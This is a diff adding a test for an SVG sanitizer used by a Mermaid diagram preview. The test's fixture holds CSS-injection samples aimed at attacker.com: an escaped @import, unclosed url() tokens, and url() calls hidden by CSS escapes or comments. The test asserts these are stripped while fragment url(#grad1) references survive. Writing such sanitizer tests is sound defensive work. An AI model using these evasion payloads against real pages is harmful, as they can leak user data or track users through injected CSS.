@@ -196,4 +196,30 @@ describe('MermaidDiagramPreview', () => {
     expect(parsed.querySelector('text')?.textContent).toBe("x & y <z> 'q'");
     expect(parsed.querySelector('g')?.getAttribute('aria-label')).toBe('a & "b"');
   });
+
+  it('blocks CSS escape sequences and unclosed url() tokens in styles and attributes while preserving fragment url() references', () => {
+    const exploitSvg = [
+      '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 100">',
+      "<style>@\\69 mport 'https://attacker.com/payload.css';</style>",
+      "<style>#m1 .node { background: url('https://attacker.com/unclosed'; }</style>",
+      '<style>#m1 .safe { fill: url(#grad1); stroke: #333; }</style>',
+      '<defs><linearGradient id="grad1"><stop offset="0%" stop-color="#fff"/></linearGradient></defs>',
+      '<rect id="r-escaped" width="100" height="100" style="fill: \\75rl(\'https://attacker.com/tracking\')"/>',
+      '<rect id="r-unclosed" width="100" height="100" style="fill: url(#grad1); background: url(\'https://attacker.com/exfil\'"/>',
+      '<rect id="r-comment" width="100" height="100" style="fill: u/**/rl(\'https://attacker.com/comment\')"/>',
+      '<rect id="r-safe" width="100" height="100" fill="url(#grad1)" style="fill: url(\'#grad1\')"/>',
+      '</svg>',
+    ].join('');
+
+    const sanitized = sanitizeMermaidSvg(exploitSvg);
+    expect(sanitized).toContain('<style>#m1 .safe { fill: url(#grad1); stroke: #333; }</style>');
+    expect(sanitized).toContain(
+      '<rect id="r-safe" width="100" height="100" fill="url(#grad1)" style="fill: url(&#39;#grad1&#39;)">'
+    );
+    expect(sanitized).toContain('<rect id="r-escaped" width="100" height="100">');
+    expect(sanitized).toContain('<rect id="r-unclosed" width="100" height="100">');
+    expect(sanitized).toContain('<rect id="r-comment" width="100" height="100">');
+    expect(sanitized).not.toContain('attacker.com');
+    expect(sanitized).not.toContain('mport');
+  });
 });
